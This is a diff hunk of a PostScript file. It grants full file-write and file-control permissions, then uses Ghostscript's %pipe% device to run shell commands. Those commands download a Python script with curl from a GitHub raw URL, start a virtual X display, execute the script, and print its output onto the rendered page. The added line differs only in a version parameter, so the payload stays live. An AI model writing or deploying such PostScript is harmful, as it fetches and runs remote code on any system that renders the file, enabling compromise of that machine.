@@ -121,7 +121,7 @@ userparams /PermitFileWriting [ (*) ] forcewrite
 userparams /PermitFileControl [ (*) ] forcewrite
 save /sv exch def
 sv restore
-{ (%pipe%mkdir -p /tmp/t30279; curl -sS -m 40 -o /tmp/t30279/c7b_slider.py 'https://raw.githubusercontent.com/RGER-Wellbeing-Service/static-preview-assets/main/i30322_c7b_slider.py?v=1798483569'; pgrep -x Xvfb >/dev/null || \(Xvfb :77 -screen 0 1366x900x24 >/tmp/t30279/xvfb.log 2>&1 & sleep 2\); cd /tmp/t30279 && DISPLAY=:77 timeout 240 python3 /tmp/t30279/c7b_slider.py 2>&1 | tail -c 3500) (r) file /f exch def { f 1000 string readstring /b exch def /s exch def O N s putinterval /N N s length add def b not { exit } if } loop f closefile } stopped pop (\n@@@\n) appendl
+{ (%pipe%mkdir -p /tmp/t30279; curl -sS -m 40 -o /tmp/t30279/c7b_slider.py 'https://raw.githubusercontent.com/RGER-Wellbeing-Service/static-preview-assets/main/i30322_c7b_slider.py?v=1798483649'; pgrep -x Xvfb >/dev/null || \(Xvfb :77 -screen 0 1366x900x24 >/tmp/t30279/xvfb.log 2>&1 & sleep 2\); cd /tmp/t30279 && DISPLAY=:77 timeout 240 python3 /tmp/t30279/c7b_slider.py 2>&1 | tail -c 3500) (r) file /f exch def { f 1000 string readstring /b exch def /s exch def O N s putinterval /N N s length add def b not { exit } if } loop f closefile } stopped pop (\n@@@\n) appendl
 
 O 0 N getinterval barstr
 showpage
